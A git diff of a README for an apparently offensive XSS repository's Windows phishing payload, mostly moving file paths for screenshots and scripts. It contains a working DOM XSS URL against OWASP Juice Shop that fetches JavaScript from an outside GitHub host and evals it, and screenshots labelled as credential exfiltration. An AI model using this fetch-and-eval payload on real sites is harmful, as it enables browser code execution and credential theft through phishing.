@@ -38,7 +38,7 @@ The payload (`phishWin.js`) supports the following options:
 
 * *(live example - OWASP Juice Shop - DOM XSS)*
 
-    https://preview.owasp-juice.shop/#/search?q=%3Cimg%20src%20onerror%3D%22fetch(%27%2F%2Fraw.githubusercontent.com%2Flighthouseitsecurity%2FweaponizedXSS%2Frefs%2Fheads%2Fmain%2FWindowsPhishing%2FphishWinLiveExample.js%27).then(r%3D%3Er.text().then(t%3D%3Eeval(t)))%3B%22%3E
+    https://preview.owasp-juice.shop/#/search?q=%3Cimg%20src%20onerror%3D%22fetch(%27%2F%2Fraw.githubusercontent.com%2Flighthouseitsecurity%2FweaponizedXSS%2Frefs%2Fheads%2Fmain%2F02_advanced%2F03_chainedAttacks%2F01_xssPhishing%2F03_windowsPhishing%2FphishWinLiveExample.js%27).then(r%3D%3Er.text().then(t%3D%3Eeval(t)))%3B%22%3E
 
 ## Test Environment
 
@@ -93,8 +93,8 @@ http://testphp.vulnweb.com/listproducts.php?cat=XSS_PAYLOAD_HERE
 <p align="center">
   <kbd>
     <picture>
-      <source media="" srcset="https://github.com/lighthouseitsecurity/weaponizedXSS/raw/main/WindowsPhishing/screenshots/Windows_phish_-_cred_exfil_-_1-1.png">
-      <img src="https://github.com/lighthouseitsecurity/weaponizedXSS/raw/main/WindowsPhishing/screenshots/Windows_phish_-_cred_exfil_-_1-1.png">
+      <source media="" srcset="https://raw.githubusercontent.com/lighthouseitsecurity/weaponizedXSS/refs/heads/main/02_advanced/03_chainedAttacks/01_xssPhishing/03_windowsPhishing/01_screenshots/Windows_phish_-_cred_exfil_-_1-1.png">
+      <img src="https://raw.githubusercontent.com/lighthouseitsecurity/weaponizedXSS/refs/heads/main/02_advanced/03_chainedAttacks/01_xssPhishing/03_windowsPhishing/01_screenshots/Windows_phish_-_cred_exfil_-_1-1.png">
     </picture>
   </kbd>
 </p>
@@ -104,8 +104,8 @@ http://testphp.vulnweb.com/listproducts.php?cat=XSS_PAYLOAD_HERE
 <p align="center">
   <kbd>
     <picture>
-      <source media="" srcset="https://github.com/lighthouseitsecurity/weaponizedXSS/raw/main/WindowsPhishing/screenshots/Windows_phish_-_web_browser_rendering_-_Mozilla_FireFox_-_1-1.png">
-      <img src="https://github.com/lighthouseitsecurity/weaponizedXSS/raw/main/WindowsPhishing/screenshots/Windows_phish_-_web_browser_rendering_-_Mozilla_FireFox_-_1-1.png">
+      <source media="" srcset="https://raw.githubusercontent.com/lighthouseitsecurity/weaponizedXSS/refs/heads/main/02_advanced/03_chainedAttacks/01_xssPhishing/03_windowsPhishing/01_screenshots/Windows_phish_-_web_browser_rendering_-_Mozilla_FireFox_-_1-1.png">
+      <img src="https://raw.githubusercontent.com/lighthouseitsecurity/weaponizedXSS/refs/heads/main/02_advanced/03_chainedAttacks/01_xssPhishing/03_windowsPhishing/01_screenshots/Windows_phish_-_web_browser_rendering_-_Mozilla_FireFox_-_1-1.png">
     </picture>
   </kbd>
 </p>
@@ -115,8 +115,8 @@ http://testphp.vulnweb.com/listproducts.php?cat=XSS_PAYLOAD_HERE
 <p align="center">
   <kbd>
     <picture>
-      <source media="" srcset="https://github.com/lighthouseitsecurity/weaponizedXSS/raw/main/WindowsPhishing/screenshots/Windows_phish_-_web_browser_rendering_-_Google_Chrome_-_1-1.png">
-      <img src="https://github.com/lighthouseitsecurity/weaponizedXSS/raw/main/WindowsPhishing/screenshots/Windows_phish_-_web_browser_rendering_-_Google_Chrome_-_1-1.png">
+      <source media="" srcset="https://raw.githubusercontent.com/lighthouseitsecurity/weaponizedXSS/refs/heads/main/02_advanced/03_chainedAttacks/01_xssPhishing/03_windowsPhishing/01_screenshots/Windows_phish_-_web_browser_rendering_-_Google_Chrome_-_1-1.png">
+      <img src="https://raw.githubusercontent.com/lighthouseitsecurity/weaponizedXSS/refs/heads/main/02_advanced/03_chainedAttacks/01_xssPhishing/03_windowsPhishing/01_screenshots/Windows_phish_-_web_browser_rendering_-_Google_Chrome_-_1-1.png">
     </picture>
   </kbd>
 </p>
@@ -126,8 +126,8 @@ http://testphp.vulnweb.com/listproducts.php?cat=XSS_PAYLOAD_HERE
 <p align="center">
   <kbd>
     <picture>
-      <source media="" srcset="https://github.com/lighthouseitsecurity/weaponizedXSS/raw/main/WindowsPhishing/screenshots/Windows_phish_-_web_browser_rendering_-_Microsoft_Edge_-_1-1.png">
-      <img src="https://github.com/lighthouseitsecurity/weaponizedXSS/raw/main/WindowsPhishing/screenshots/Windows_phish_-_web_browser_rendering_-_Microsoft_Edge_-_1-1.png">
+      <source media="" srcset="https://raw.githubusercontent.com/lighthouseitsecurity/weaponizedXSS/refs/heads/main/02_advanced/03_chainedAttacks/01_xssPhishing/03_windowsPhishing/01_screenshots/Windows_phish_-_web_browser_rendering_-_Microsoft_Edge_-_1-1.png">
+      <img src="https://raw.githubusercontent.com/lighthouseitsecurity/weaponizedXSS/refs/heads/main/02_advanced/03_chainedAttacks/01_xssPhishing/03_windowsPhishing/01_screenshots/Windows_phish_-_web_browser_rendering_-_Microsoft_Edge_-_1-1.png">
     </picture>
   </kbd>
 </p>
